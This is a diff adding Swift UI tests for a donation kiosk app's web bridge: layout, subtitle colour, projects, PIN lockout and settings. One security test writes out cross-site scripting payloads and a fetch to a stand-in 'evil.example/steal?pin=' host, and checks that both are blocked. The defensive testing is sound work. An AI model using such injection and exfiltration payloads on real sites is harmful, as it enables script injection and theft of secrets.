@@ -14,7 +14,11 @@ final class WebUIBridgeTests: XCTestCase {
         var payments: [(Int, String, String)] = []
         var opened: [String] = []
         var setupOpened = 0
+        var unlocked = true                                    // the settings / wizard tests run "after the PIN"
         init() { store.save(json: "{\"setupDone\":true}") }   // kiosk tests start past the wizard
+        func isAdminUnlocked() -> Bool { unlocked }
+        func isSetupDone() -> Bool { store.load()["setupDone"] as? Bool ?? false }
+        func pinStatus() -> String { store.pinStatusJSON() }
         func getConfig() -> String { store.loadJSONString() }
         func saveConfig(_ json: String) -> Bool { store.save(json: json) }
         func checkPin(_ pin: String) -> Bool { store.checkPin(pin) }
@@ -82,6 +86,14 @@ final class WebUIBridgeTests: XCTestCase {
                 if let error { c.resume(throwing: error) } else { c.resume(returning: result) }
             }
         }
+    }
+
+    /// Changes the stored config (defaults + saved keys) the next page load will read.
+    private func saveConfig(_ change: (inout [String: Any]) -> Void) {
+        var cfg = host.store.load()
+        change(&cfg)
+        let data = try! JSONSerialization.data(withJSONObject: cfg)
+        XCTAssertTrue(host.store.save(json: String(data: data, encoding: .utf8)!))
     }
 
     /// XCTAssert* take autoclosures, which cannot `await`; evaluate first, then assert.
@@ -196,6 +208,155 @@ final class WebUIBridgeTests: XCTestCase {
         try await js("['1','2','3','4'].forEach(k => [...document.querySelectorAll('#pin-keypad .key')].find(b => b.textContent === k).click()); document.getElementById('btn-pin-ok').click();")
         try await waitUntil("!document.getElementById('pin-modal').classList.contains('open')")
         XCTAssertEqual(host.opened, ["1111", "1234"])
+    }
+
+    // MARK: Home layout (header, projects)
+
+    func testHeaderHasOneLanguageButtonSymmetricToSupportWithTheLogoCentred() async throws {
+        for size in [CGSize(width: 1180, height: 820), CGSize(width: 820, height: 1180)] {
+            webView.frame = CGRect(origin: .zero, size: size)
+            try await load(KioskSchemeHandler.kioskURL)
+            try await waitUntil("document.querySelectorAll('.amt').length === 7")
+            try await expect("document.querySelectorAll('#lang-wrap > button').length", 1, "one language button")
+            try await expect("(() => { const a = document.getElementById('lang-btn').getBoundingClientRect(), b = document.getElementById('support-btn').getBoundingClientRect(); return Math.abs(a.width - b.width) < 0.6 && Math.abs(a.height - b.height) < 0.6 && Math.abs(a.left - (innerWidth - b.right)) < 1.5 && Math.abs(a.top - b.top) < 0.6; })()", true, "language and support buttons mirror each other \(size)")
+            try await expect("(() => { const l = document.getElementById('logo').getBoundingClientRect(); return Math.abs(l.left + l.width / 2 - innerWidth / 2) < 1.5; })()", true, "logo centred \(size)")
+            try await expect("[...document.querySelectorAll('.hdr-btn span')].every(s => s.scrollWidth <= s.clientWidth)", true, "labels not cut \(size)")
+            try await expect("getComputedStyle(document.getElementById('lang-btn')).backgroundColor === getComputedStyle(document.getElementById('support-btn')).backgroundColor", true, "both buttons in the same colour")
+            try await expect("getComputedStyle(document.getElementById('lang-btn')).backgroundColor", "rgb(247, 243, 234)", "the background colour")
+        }
+        try await js("document.getElementById('lang-btn').click()")
+        try await expect("document.getElementById('lang-menu').classList.contains('open')", true)
+        try await expect("[...document.querySelectorAll('.lang-item')].filter(e => e.offsetParent !== null).map(e => e.dataset.lang).join()", "en,ar")
+        try await js("document.querySelector('.lang-item[data-lang=\"en\"]').click()")
+        try await expect("document.getElementById('lang-btn').getAttribute('aria-label')", "English")
+        try await expect("document.getElementById('lang-menu').classList.contains('open')", false)
+    }
+
+    func testSubtitleColourComesFromTheConfig() async throws {
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await expect("getComputedStyle(document.getElementById('t-sub')).color", "rgb(201, 162, 74)", "default: accent colour")
+        saveConfig { $0["subtitleColor"] = "#7a1029" }
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await expect("getComputedStyle(document.getElementById('t-sub')).color", "rgb(122, 16, 41)")
+    }
+
+    func testProjectsShowDescriptionAndSwitchingThemOffGrowsTheSlider() async throws {
+        webView.frame = CGRect(x: 0, y: 0, width: 820, height: 1180)      // portrait: the slider sits below the amounts
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await expect("document.getElementById('btn-projects').hidden", false)
+        let on = try await js("document.getElementById('slider').getBoundingClientRect().height") as? Double ?? .infinity
+        try await js("document.getElementById('btn-projects').click()")
+        try await expect("document.querySelector('#proj-list .p-title').textContent", "Projekt Moscheekauf – Eisenstraße 51, Dortmund")
+        try await expect("document.querySelector('#proj-list .p-text').textContent.includes('Eisenstraße 51')", true, "description shown")
+        saveConfig { $0["projectsEnabled"] = false }
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await expect("document.getElementById('btn-projects').hidden", true)
+        let off = try await js("document.getElementById('slider').getBoundingClientRect().height") as? Double ?? 0
+        XCTAssertGreaterThan(off, on + 10, "slider takes the space of the projects link")
+    }
+
+    // MARK: Security
+
+    func testPinDialogLocksAfterFiveWrongPins() async throws {
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await js("for (let i = 0; i < 5; i++) document.getElementById('logo').click();")
+        func enter(_ pin: String) -> String {
+            "'\(pin)'.split('').forEach(k => [...document.querySelectorAll('#pin-keypad .key')].find(b => b.textContent === k).click()); document.getElementById('btn-pin-ok').click(); 0"
+        }
+        for attempt in 1...4 {
+            try await js(enter("0000"))
+            try await waitUntil("document.getElementById('pin-error').textContent !== ''")
+            try await expect("document.getElementById('pin-error').textContent", "Falsche PIN", "attempt \(attempt)")
+        }
+        try await js(enter("0000"))
+        try await waitUntil("document.getElementById('pin-error').textContent.startsWith('Zu viele Versuche')")
+        try await expect("document.getElementById('btn-pin-ok').disabled", true)
+        XCTAssertEqual(host.opened.count, 5)
+        XCTAssertTrue(host.store.pinGuard.isLocked, "locked natively, not only in the page")
+        try await js(enter("1234"))                                   // the right PIN: keypad and OK are disabled
+        try await Task.sleep(nanoseconds: 300_000_000)
+        XCTAssertEqual(host.opened.count, 5, "no further attempt reaches the app while locked")
+        XCTAssertFalse(host.store.checkPin("1234"), "and the app itself refuses the right PIN while locked")
+    }
+
+    func testAdminBridgeMethodsAreRefusedFromTheKioskPage() async throws {
+        host.unlocked = false                                          // the donor-facing page: no PIN entered
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        let calls = "[['saveConfig', ['{\"setupDone\":true,\"testMode\":false,\"org\":{\"name\":\"HACKED\"}}']], ['setPin', ['0000']], ['getDonations', [100]], ['sumupLogout', []], ['deleteFile', ['/files/donations.jsonl']], ['shareDonations', []]]"
+        try await js("window.__r = {}; for (const [m, args] of \(calls)) window.KioskNative[m](...args).then(() => { window.__r[m] = 'ok'; }, () => { window.__r[m] = 'refused'; }); 0")
+        try await waitUntil("Object.keys(window.__r).length === 6")
+        for m in ["saveConfig", "setPin", "getDonations", "sumupLogout", "deleteFile", "shareDonations"] { try await expect("window.__r.\(m)", "refused", m) }
+        XCTAssertEqual(host.store.load()["testMode"] as? Bool, true, "config untouched")
+        XCTAssertEqual((host.store.load()["org"] as? [String: Any])?["name"] as? String, "AL HUDA Institution e.V.")
+        XCTAssertFalse(host.store.hasCustomPin, "PIN untouched")
+        // the donor-facing calls still work
+        try await js("window.KioskNative.getConfig().then(c => { window.__name = JSON.parse(c).org.name; }); 0")
+        try await waitUntil("window.__name === 'AL HUDA Institution e.V.'")
+    }
+
+    func testHostileConfigTextStaysTextAndInlineScriptIsBlocked() async throws {
+        let x = #"<img src=x onerror="window.__xss=1"><script>window.__xss=2</script><svg onload=window.__xss=3>"#
+        saveConfig {
+            $0["org"] = ["name": x, "address": x, "logo": "https://evil.example/logo.png"]
+            $0["texts"] = ["de": ["title": x, "subtitle": x, "hadithArabic": x, "hadithText": x]]
+            $0["projects"] = [["title": ["de": x], "text": ["de": x]]]
+            $0["support"] = ["email": x, "phone": x]
+            $0["slides"] = [["src": "/assets/kiosk/01-mosque.jpg", "title": ["de": x]], ["src": "https://evil.example/s.png"], ["src": "javascript:window.__xss=4"]] as [[String: Any]]
+            $0["background"] = ["color": "red;background:url(https://evil.example/c.png)", "image": "https://evil.example/bg.png"]
+            $0["categories"] = [["id": "a", "enabled": true, "icon": "constructor", "label": ["de": x]], ["id": "b", "enabled": true, "icon": "<svg onload=1>", "label": ["de": x]]] as [[String: Any]]
+            $0["defaultLanguage"] = "constructor"
+            $0["buttonColor"] = "\"><script>window.__xss=5</script>"
+        }
+        try await load(KioskSchemeHandler.kioskURL)
+        try await waitUntil("document.querySelectorAll('.amt').length === 7")
+        try await expect("document.getElementById('t-title').textContent", x, "shown literally")
+        try await js("document.getElementById('btn-projects').click(); document.getElementById('support-btn').click(); 0")
+        try await expect("window.__xss === undefined", true, "no script from config text")
+        try await expect("document.querySelectorAll('img[onerror], svg[onload], script:not([src]), iframe').length", 0, "no elements from config text")
+        try await expect("document.getElementById('logo').getAttribute('src')", "logo-default.png", "remote logo refused")
+        try await expect("document.querySelectorAll('.slide').length", 1, "only the bundled slide")
+        try await expect("document.body.style.backgroundImage", "", "remote background refused")
+        try await expect("document.documentElement.lang", "de", "unknown language falls back")
+        // Even markup that did get into the page cannot run script or call out: the pages' Content-Security-Policy forbids it.
+        let inject = "document.body.insertAdjacentHTML('beforeend', '<img src=\"missing.png\" onerror=\"window.__xss=6\"><div id=\"probe\" onclick=\"window.__xss=7\"></div>'); const s = document.createElement('script'); s.textContent = 'window.__xss=8'; document.body.append(s); document.getElementById('probe').click(); window.__fetch = 'pending'; fetch('https://evil.example/steal?pin=1234').then(() => { window.__fetch = 'sent'; }, () => { window.__fetch = 'blocked'; }); 0"
+        try await js(inject)
+        try await waitUntil("window.__fetch !== 'pending'")
+        try await Task.sleep(nanoseconds: 400_000_000)                 // time for the image error / click handlers, had they been allowed
+        try await expect("window.__fetch", "blocked", "page script cannot send data to another server")
+        try await expect("window.__xss === undefined", true, "inline handlers and inline script are blocked")
+    }
+
+    // MARK: Settings
+
+    func testSettingsSaveProjectsSubtitleColourAndShowPickedImages() async throws {
+        try await load(KioskSchemeHandler.settingsURL)
+        try await waitUntil("document.getElementById('org-name').value !== ''")
+        try await expect("document.getElementById('pin-default-warn').hidden", false, "warning while the PIN is still 1234")
+        // subtitle colour + text
+        try await js("document.querySelectorAll('#sub-swatches .sw')[4].click(); const t = document.getElementById('sub-text'); t.value = 'Hilf mit'; t.dispatchEvent(new Event('input')); 0")
+        // projects: add one with a description, switch the list on the kiosk off
+        try await js("document.querySelector('#nav button[data-tab=\"projects\"]').click(); document.getElementById('btn-proj-add').click(); const row = document.querySelectorAll('#proj-list .proj-item')[1]; const set = (el, v) => { el.value = v; el.dispatchEvent(new Event('input')); }; set(row.querySelector('.proj-title'), 'Neuer Brunnen'); set(row.querySelector('.proj-text'), 'Wir bauen einen Brunnen.'); document.getElementById('proj-enabled').click(); document.getElementById('btn-save').click(); 0")
+        try await waitUntil("document.getElementById('save-msg').textContent.includes('Gespeichert')")
+        let cfg = host.store.load()
+        XCTAssertEqual(cfg["subtitleColor"] as? String, "#7a1029")
+        XCTAssertEqual(((cfg["texts"] as? [String: Any])?["de"] as? [String: Any])?["subtitle"] as? String, "Hilf mit")
+        XCTAssertEqual(cfg["projectsEnabled"] as? Bool, false)
+        let projects = cfg["projects"] as? [[String: Any]]
+        XCTAssertEqual(projects?.count, 2)
+        XCTAssertEqual((projects?.last?["title"] as? [String: String])?["de"], "Neuer Brunnen")
+        XCTAssertEqual((projects?.last?["text"] as? [String: String])?["de"], "Wir bauen einen Brunnen.")
+        // a picked slider image appears in the list at once (native callback)
+        try await js("document.querySelector('#nav button[data-tab=\"slides\"]').click()")
+        let before = try await js("document.querySelectorAll('#slide-list .slide-item').length") as? Int ?? -1
+        try await js(KioskBridge.callbackScript("Kiosk_onImagePicked", ["slide", "/assets/kiosk/02-spende.jpg"]))
+        try await waitUntil("document.querySelectorAll('#slide-list .slide-item').length === \(before + 1)")
+        try await waitUntil("[...document.querySelectorAll('#slide-list img')].every(i => i.complete && i.naturalWidth > 0)")
     }
 
     func testSettingsPageSavesThroughTheBridge() async throws {
